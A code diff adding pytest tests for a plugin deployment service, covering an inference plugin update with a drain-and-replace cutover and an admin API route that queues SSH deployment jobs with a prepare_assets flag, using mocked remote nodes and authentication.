+        remote_endpoint_prober=lambda *_a: (
+            {"ready": True, "compute": {"effective_device": "cuda"}},
+            {},
+        ),
+    )
+    monkeypatch.setattr(
+        runner,
+        "_check_installation_in_flight",
+        lambda *_a, **_kw: {"in_flight_jobs": 0},
+    )
+    monkeypatch.setattr(
+        runner,
+        "_run_fixed_sample_smoke",
+        lambda *a, **kw: {"ok": True},
+    )
+    monkeypatch.setattr(
+        runner,
+        "_perform_cutover_with_reconciliation",
+        lambda *a, **kw: ({"previous_retired": True, "migrated_project_ids": []}, None),
+    )
+    runner._save_ssh_target_mapping(old_id, ssh_target)
+    runner.write_heartbeat()
+
+    upd_job = store.reserve(
+        action="update_inference_plugin",
+        payload={
+            "installation_id": old_id,
+            "expected_revision": old_act.installation.revision,
+            "remote_node_id": remote_node_id,
+            "candidate_image": cand_image,
+            "cutover_strategy": "drain_and_replace",
+            "confirm_interruption": True,
+            "confirm_permission_expansion": True,
+            "auto_approve_official_assets": True,
+            "catalog_verified_official": True,
+            "catalog_expected_identity": _official_container_identity(
+                image_ref=cand_image, version="2.0.0", device="cuda"
+            ),
+        },
+        requested_by_id=str(uuid.uuid4()),
+        requested_by_role="super_admin",
+        expected_deployment="local",
+        expected_runner_id=runner.runner_id,
+    )
+    store.publish(upd_job["id"])
+    done = runner.poll_once()
+    assert done is not None and done["status"] == "succeeded", done.get("error")
+    assert order == [
+        "prepare_assets",
+        "qualify",
+        "deploy_container",
+        "inspect_remote_assets",
+    ]
+    assert len(approved_updates) == 1
+    cand_approved_id, upd_obj = approved_updates[0]
+    assert cand_approved_id == done["result"]["candidate_installation_id"]
+    assert upd_obj.descriptor.asset_manifest_sha256 == cand_asset_sha
+
+
+@pytest.mark.parametrize(
+    ("supplied_prepare_assets", "expected_prepare_assets"),
+    [(False, False), (None, True)],
+)
+def test_ssh_http_route_accepts_prepare_assets_flag_and_stores_summary(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+    supplied_prepare_assets: bool | None,
+    expected_prepare_assets: bool,
+) -> None:
+    queue_dir = tmp_path / "ops"
+    store = PluginDeployJobStore(queue_dir)
+    store.record_node_heartbeat(
+        {
+            "deployment": "local",
+            "runner_id": "runner-local-1",
+            "endpoint_host": "127.0.0.1",
+            "allowed_image_hosts": ["ghcr.io"],
+            "docker_network": "yoao-plugins",
+            "allowed_ports": [8005],
+            "available_gpus": [],
+            "owned_installations": [],
+            "requires_inspection": False,
+        }
+    )
+
+    paired_node_id = uuid.uuid4()
+    fp_value = f"SHA256:{'F' * 43}"
+    paired_record = {
+        "id": str(paired_node_id),
+        "name": "ssh-gpu-node",
+        "ssh_host": "192.168.1.90",
+        "ssh_port": 22,
+        "ssh_username": "ubuntu",
+        "host_key_fingerprint": fp_value,
+        "status": "paired",
+        "auth_method": "private_key",
+    }
+
+    async def _fake_bind_install_source(payload, **_kw):
+        payload["catalog_verified_official"] = True
+
+    monkeypatch.setattr(deployments_api, "get_plugin_deploy_store", lambda: store)
+    monkeypatch.setattr(
+        deployments_api, "bind_install_source", _fake_bind_install_source
+    )
+    monkeypatch.setattr(
+        "app.services.remote_compute_nodes.get_remote_compute_node",
+        AsyncMock(return_value=paired_record),
+    )
+    monkeypatch.setattr(
+        "app.api.v1.admin_plugin_deployments.AuditService.log",
+        AsyncMock(),
+    )
+
+    app = FastAPI()
+    app.include_router(deployments_api.router, prefix="/api/v1")
+    admin_user = IdentityActorFacts(
+        id=uuid.uuid4(),
+        name="Admin",
+        email="admin@example.com",
+        role=UserRole.SUPER_ADMIN,
+        is_active=True,
+    )
+    fake_db = MagicMock()
+    fake_db.commit = AsyncMock()
+    fake_db.rollback = AsyncMock()
+    app.dependency_overrides[get_current_user] = lambda: admin_user
+    app.dependency_overrides[require_plugin_deployer_auth] = lambda: admin_user
+    app.dependency_overrides[get_db] = lambda: fake_db
+
+    deploy_ssh_body: dict[str, object] = {
+        "name": "remote-ocr-prep-flag",
+        "remote_node_id": str(paired_node_id),
+        "runtime_mode": "container",
+        "image": f"ghcr.io/yoao-labs/rapidocr-cuda@sha256:{'b' * 64}",
+        "host_port": 8005,
+        "source_tier": "official",
+    }
+    if supplied_prepare_assets is not None:
+        deploy_ssh_body["prepare_assets"] = supplied_prepare_assets
+
+    with TestClient(app) as client:
+        resp = client.post(
+            "/api/v1/admin/plugin-deployments/jobs",
+            json={
+                "action": "deploy_inference_ssh",
+                "expected_deployment": "local",
+                "expected_runner_id": "runner-local-1",
+                "deploy_ssh": deploy_ssh_body,
+            },
+        )
+        assert resp.status_code == 202, resp.text
+        data = resp.json()
+        assert data["request_summary"]["prepare_assets"] is expected_prepare_assets
+        persisted = json.loads((queue_dir / f"{data['id']}.json").read_text())
+        assert persisted["payload"]["prepare_assets"] is expected_prepare_assets
